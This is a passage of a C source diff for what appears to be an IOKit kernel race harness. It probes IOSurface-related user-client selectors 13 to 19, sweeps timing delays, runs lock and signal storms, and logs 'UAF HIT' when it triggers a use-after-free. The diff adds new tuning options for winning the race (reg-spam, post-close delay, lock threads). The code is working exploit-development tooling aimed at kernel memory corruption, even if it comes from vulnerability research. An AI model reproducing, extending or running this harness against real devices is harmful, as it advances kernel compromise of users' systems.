+            cfg->storm_ms > 0
+                ? (uint64_t)cfg->storm_ms
+                : 200;
+
+        deadline =
+            now_ns() +
+            duration_ms * 1000000ull;
+
+        while (now_ns() < deadline &&
+               !stop_requested()) {
+            sleep_us(1000);
+        }
+
+        kern_lock_storm_stop();
+    }
 
     if (cfg->storm_threads > 0) {
         uint64_t deadline;
@@ -1236,16 +1687,18 @@ static int run_one_iteration(
             ) * 1000000ull;
 
         for (i = 0;
-             i < cfg->storm_threads && !g_stop_flag;
+             i < cfg->storm_threads &&
+             !stop_requested();
              i++) {
             if (kern_signal_walk() != 0) {
                 *out_mask |= OUT_UAF_HIT;
 
                 rlog(
-                    "*** UAF HIT in signal path "
-                    "(storm worker %d) ***",
+                    "*** UAF HIT in model signal path "
+                    "(worker %d) ***",
                     i
                 );
+
                 break;
             }
 
@@ -1255,10 +1708,12 @@ static int run_one_iteration(
     }
 
     /*
-     * The registered source surface must remain alive through all of
-     * the operations above.
+     * Release the retained source surface only after close,
+     * post-close calls, reference teardown and signal walks.
      */
     kern_iter_cleanup(ctx.conn);
+
+    pthread_mutex_destroy(&ctx.mutex);
 
     if (*out_mask == 0)
         *out_mask = OUT_NONE;
@@ -1286,15 +1741,17 @@ static uint64_t sweep_next(
 int rh_run(const rh_cfg_t *cfg)
 {
     rh_state_t state;
+
     uint64_t delay;
     uint64_t done;
     uint64_t i;
+
     int resumed;
 
     if (!cfg)
         return -1;
 
-    g_stop_flag = 0;
+    clear_stop_flag();
 
     resumed = state_load(&state) == 0;
     done = 0;
@@ -1303,6 +1760,7 @@ int rh_run(const rh_cfg_t *cfg)
         memset(&state, 0, sizeof(state));
 
         delay = cfg->delay_min_us;
+
         state.delay_us = delay;
         state.iters_done = 0;
     } else {
@@ -1317,13 +1775,14 @@ int rh_run(const rh_cfg_t *cfg)
                 done,
                 cfg->iters
             );
+
             return 0;
         }
 
         rlog(
             "=== RESUME: iter=%" PRIu64
-            " delay=%" PRIu64 "us "
-            "wins_p1=%" PRIu64
+            " delay=%" PRIu64
+            "us wins_p1=%" PRIu64
             " wins_p2=%" PRIu64
             " uaf=%" PRIu64 " ===",
             done,
@@ -1336,6 +1795,7 @@ int rh_run(const rh_cfg_t *cfg)
 
     state.version = 1;
     state.phase = (int)cfg->phase;
+
     state.delay_min_us = cfg->delay_min_us;
     state.delay_max_us = cfg->delay_max_us;
     state.delay_step_us = cfg->delay_step_us;
@@ -1343,32 +1803,49 @@ int rh_run(const rh_cfg_t *cfg)
 
     if (!resumed) {
         rlog(
-            "=== START phase=%d iters=%" PRIu64
-            " sweep=[%" PRIu64 "..%" PRIu64
-            "] step=%" PRIu64 " ===",
+            "=== START phase=%d "
+            "iters=%" PRIu64
+            " sweep=[%" PRIu64
+            "..%" PRIu64
+            "] step=%" PRIu64
+            " reg_spam=%" PRIu64
+            " post_close_us=%" PRIu64
+            " lock_during=%d ===",
             state.phase,
             cfg->iters,
             cfg->delay_min_us,
             cfg->delay_max_us,
-            cfg->delay_step_us
+            cfg->delay_step_us,
+            cfg->reg_spam,
+            cfg->post_close_us,
+            cfg->lock_during
         );
     }
 
     for (i = done;
-         i < cfg->iters && !g_stop_flag;
+         i < cfg->iters && !stop_requested();
          i++) {
         int mask;
         int rc;
+
         uint64_t started;
         uint64_t duration;
+
         char names[160];
 
         mask = 0;
+
         g_iter_cur = i;
         g_delay_cur = delay;
 
         started = now_ns();
-        rc = run_one_iteration(cfg, delay, &mask);
+
+        rc = run_one_iteration(
+            cfg,
+            delay,
+            &mask
+        );
+
         duration = now_ns() - started;
 
         if (rc == 0) {
@@ -1395,12 +1872,18 @@ int rh_run(const rh_cfg_t *cfg)
 
         state_save(&state);
 
-        outcome_names(mask, names, sizeof(names));
+        outcome_names(
+            mask,
+            names,
+            sizeof(names)
+        );
 
         rlog(
-            "iter %" PRIu64 "/%" PRIu64
+            "iter %" PRIu64
+            "/%" PRIu64
             " delay=%" PRIu64
-            "us outcome=%s dur=%" PRIu64 "ns",
+            "us outcome=%s "
+            "dur=%" PRIu64 "ns",
             i + 1,
             cfg->iters,
             delay,
@@ -1427,7 +1910,9 @@ int rh_run(const rh_cfg_t *cfg)
 
 void rh_stop(void)
 {
+    pthread_mutex_lock(&g_control_mtx);
     g_stop_flag = 1;
+    pthread_mutex_unlock(&g_control_mtx);
 }
 
 uint64_t rh_current_iter(void)
@@ -1448,7 +1933,12 @@ int rh_init(const char *state_dir)
     if (!state_dir)
         return -1;
 
-    snprintf(directory, sizeof(directory), "%s", state_dir);
+    snprintf(
+        directory,
+        sizeof(directory),
+        "%s",
+        state_dir
+    );
 
     length = strlen(directory);
 
@@ -1473,8 +1963,12 @@ int rh_init(const char *state_dir)
         RH_LOG_FILE
     );
 
+    pthread_mutex_lock(&g_log_mtx);
+
     if (!g_log)
         g_log = fopen(g_log_path, "a");
+
+    pthread_mutex_unlock(&g_log_mtx);
 
     return g_log ? 0 : -1;
 }
@@ -1492,13 +1986,13 @@ void rh_deinit(void)
 }
 
 /* ---------------------------------------------------------------------- */
-/* Correct dispatch-form probe                                            */
+/* Correct selector-form probe                                            */
 /* ---------------------------------------------------------------------- */
 
 int rh_probe_selectors(void)
 {
     rlog(
-        "=== PROBE: final dispatch forms; "
+        "=== PROBE: verified dispatch forms; "
         "outputs NULL where c2/c3 are zero ==="
     );
 
@@ -1507,6 +2001,7 @@ int rh_probe_selectors(void)
         io_service_t service;
         io_connect_t conn;
         mach_port_t wake;
+
         kern_return_t kr;
 
         IOSurfaceRef surface;
@@ -1516,6 +2011,7 @@ int rh_probe_selectors(void)
         surface = NULL;
         surface_id = 0;
         event_key = 0;
+
         wake = MACH_PORT_NULL;
         conn = MACH_PORT_NULL;
 
@@ -1539,7 +2035,11 @@ int rh_probe_selectors(void)
         IOObjectRelease(service);
 
         if (kr != KERN_SUCCESS) {
-            rlog("probe: IOServiceOpen rc=0x%x", kr);
+            rlog(
+                "probe: IOServiceOpen rc=0x%x",
+                kr
+            );
+
             return -1;
         }
 
@@ -1559,7 +2059,11 @@ int rh_probe_selectors(void)
         }
 
         if (kr != KERN_SUCCESS) {
-            rlog("probe: wake-port setup rc=0x%x", kr);
+            rlog(
+                "probe: wake setup rc=0x%x",
+                kr
+            );
+
             IOServiceClose(conn);
             return -1;
         }
@@ -1569,13 +2073,17 @@ int rh_probe_selectors(void)
         if (surface)
             surface_id = IOSurfaceGetID(surface);
 
-        rlog("probe: surface id=0x%x", surface_id);
+        rlog(
+            "probe: surface id=0x%x",
+            surface_id
+        );
 
-        /* sel16: one scalar input, one scalar output. */
+        /* sel16: scalar input -> scalar output. */
         {
             uint64_t input[1];
             uint64_t output[1];
             uint32_t output_count;
+
             kern_return_t result;
 
             input[0] = surface_id;
@@ -1601,21 +2109,29 @@ int rh_probe_selectors(void)
             }
 
             rlog(
-                "probe sel=16 scal1in+scal1out "
+                "probe sel=16 "
+                "scal1in+scal1out "
                 "rc=0x%x key=0x%llx",
                 result,
                 (unsigned long long)event_key
             );
         }
 
-        /* sel13: 40-byte structure output only. */
+        /* sel13: struct40 output. */
         {
             uint8_t output_buffer[40];
             size_t output_size;
+
             kern_return_t result;
 
-            memset(output_buffer, 0, sizeof(output_buffer));
-            output_size = sizeof(output_buffer);
+            memset(
+                output_buffer,
+                0,
+                sizeof(output_buffer)
+            );
+
+            output_size =
+                sizeof(output_buffer);
 
             result = IOConnectCallMethod(
                 conn,
@@ -1631,13 +2147,14 @@ int rh_probe_selectors(void)
             );
 
             rlog(
-                "probe sel=13 struct40out rc=0x%x size=%zu",
+                "probe sel=13 struct40out "
+                "rc=0x%x size=%zu",
                 result,
                 output_size
             );
         }
 
-        /* sel14 and sel15: two scalar inputs, no outputs. */
+        /* sel14/15: two scalar inputs, no outputs. */
         {
             uint64_t input[2];
             kern_return_t result;
@@ -1682,21 +2199,24 @@ int rh_probe_selectors(void)
             );
         }
 
-        /* sel17: async reference + struct24, no outputs. */
+        /* sel17: async + struct24, no outputs. */
         {
             uint64_t references[1];
             uint64_t input24[3];
+
             uint64_t bad_output[2];
             uint32_t bad_output_count;
 
             kern_return_t result;
             kern_return_t control_result;
 
-            references[0] = 0x41414141ull;
+            references[0] =
+                0x41414141ull;
 
             input24[0] = 0;
             input24[1] = event_key;
-            input24[2] = 0x41414141ull;
+            input24[2] =
+                0x41414141ull;
 
             result = IOConnectCallAsyncMethod(
                 conn,
@@ -1715,42 +2235,44 @@ int rh_probe_selectors(void)
             );
 
             rlog(
-                "probe sel=17 async struct24 rc=0x%x%s",
+                "probe sel=17 async struct24 "
+                "rc=0x%x%s",
                 result,
                 result == KERN_SUCCESS
                     ? " <- INSERT RETURNED SUCCESS"
                     : ""
             );
 
-            /* Negative control: forbidden scalar outputs. */
             bad_output[0] = 0;
             bad_output[1] = 0;
             bad_output_count = 2;
 
-            control_result = IOConnectCallAsyncMethod(
-                conn,
-                17,
-                wake,
-                references,
-                1,
-                NULL,
-                0,
-                input24,
-                sizeof(input24),
-                bad_output,
-                &bad_output_count,
-                NULL,
-                NULL
-            );
+            control_result =
+                IOConnectCallAsyncMethod(
+                    conn,
+                    17,
+                    wake,
+                    references,
+                    1,
+                    NULL,
+                    0,
+                    input24,
+                    sizeof(input24),
+                    bad_output,
+                    &bad_output_count,
+                    NULL,
+                    NULL
+                );
 
             rlog(
                 "probe sel=17 +2 scalar outputs "
-                "control rc=0x%x expected=0xe00002c2",
+                "control rc=0x%x "
+                "expected=0xe00002c2",
                 control_result
             );
         }
 
-        /* sel18: struct24 input, no async reference or outputs. */
+        /* sel18: struct24 removal, no outputs. */
         {
             uint64_t input24[3];
             kern_return_t result;
@@ -1773,12 +2295,13 @@ int rh_probe_selectors(void)
             );
 
             rlog(
-                "probe sel=18 struct24 remove rc=0x%x",
+                "probe sel=18 struct24 remove "
+                "rc=0x%x",
                 result
             );
         }
 
-        /* sel19: variable-size NUL-terminated input. */
+        /* sel19: variable-size string input. */
         {
             uint8_t input[8];
             kern_return_t result;
@@ -1800,7 +2323,8 @@ int rh_probe_selectors(void)
             );
 
             rlog(
-                "probe sel=19 varsize string rc=0x%x",
+                "probe sel=19 varsize string "
+                "rc=0x%x",
                 result
             );
         }
@@ -1832,7 +2356,7 @@ int rh_probe_selectors(void)
 }
 
 /* ---------------------------------------------------------------------- */
-/* CLI entry point                                                        */
+/* CLI                                                                    */
 /* ---------------------------------------------------------------------- */
 
 #ifndef RH_NO_MAIN
@@ -1840,7 +2364,9 @@ int rh_probe_selectors(void)
 int main(int argc, char **argv)
 {
     rh_cfg_t cfg;
+
     const char *directory;
+
     int do_probe;
     int do_reset;
     int i;
@@ -1854,12 +2380,18 @@ int main(int argc, char **argv)
 
     cfg.phase = RH_PHASE_BOTH;
     cfg.iters = 100;
+
     cfg.delay_min_us = 0;
     cfg.delay_max_us = 500;
     cfg.delay_step_us = 25;
+
     cfg.storm_threads = 1;
     cfg.storm_ms = 200;
     cfg.hold_ms = 50;
+
+    cfg.reg_spam = 1;
+    cfg.post_close_us = 700;
+    cfg.lock_during = 0;
 
     for (i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--iters") &&
@@ -1888,7 +2420,9 @@ int main(int argc, char **argv)
             !strcmp(argv[i], "--phase") &&
             i + 1 < argc
         ) {
-            const char *phase = argv[++i];
+            const char *phase;
+
+            phase = argv[++i];
 
             if (!strcmp(phase, "inflight"))
                 cfg.phase = RH_PHASE_INFLIGHT;
@@ -1900,7 +2434,8 @@ int main(int argc, char **argv)
             !strcmp(argv[i], "--hold-ms") &&
             i + 1 < argc
         ) {
-            cfg.hold_ms = atoi(argv[++i]);
+            cfg.hold_ms =
+                atoi(argv[++i]);
         } else if (
             !strcmp(argv[i], "--storm") &&
             i + 1 < argc
@@ -1912,6 +2447,24 @@ int main(int argc, char **argv)
             i + 1 < argc
         ) {
             cfg.storm_ms =
+                atoi(argv[++i]);
+        } else if (
+            !strcmp(argv[i], "--reg-spam") &&
+            i + 1 < argc
+        ) {
+            cfg.reg_spam =
+                strtoull(argv[++i], NULL, 10);
+        } else if (
+            !strcmp(argv[i], "--post-close-us") &&
+            i + 1 < argc
+        ) {
+            cfg.post_close_us =
+                strtoull(argv[++i], NULL, 10);
+        } else if (
+            !strcmp(argv[i], "--lock-during") &&
+            i + 1 < argc
+        ) {
+            cfg.lock_during =
                 atoi(argv[++i]);
         } else if (!strcmp(argv[i], "--probe")) {
             do_probe = 1;
@@ -1925,7 +2478,8 @@ int main(int argc, char **argv)
         } else {
             fprintf(
                 stderr,
-                "usage: %s [--iters N] "
+                "usage: %s "
+                "[--iters N] "
                 "[--phase inflight|postclose|both] "
                 "[--delay-min US] "
                 "[--delay-max US] "
@@ -1933,13 +2487,23 @@ int main(int argc, char **argv)
                 "[--hold-ms MS] "
                 "[--storm N] "
                 "[--storm-ms MS] "
+                "[--reg-spam N] "
+                "[--post-close-us US] "
+                "[--lock-during N] "
                 "[--probe] [--reset] "
                 "[--dir PATH]\n",
                 argv[0]
             );
+
             return 2;
         }
     }
+
+    if (cfg.lock_during < 0)
+        cfg.lock_during = 0;
+
+    if (cfg.lock_during > RH_MAX_LOCK_THREADS)
+        cfg.lock_during = RH_MAX_LOCK_THREADS;
 
     if (rh_init(directory) != 0) {
         fprintf(
@@ -1947,6 +2511,7 @@ int main(int argc, char **argv)
             "rh_init failed for %s\n",
             directory
         );
+
         return 1;
     }
 
@@ -1965,4 +2530,4 @@ int main(int argc, char **argv)
     return rc;
 }
 
-#endif /* RH_NO_MAIN */
+#endif
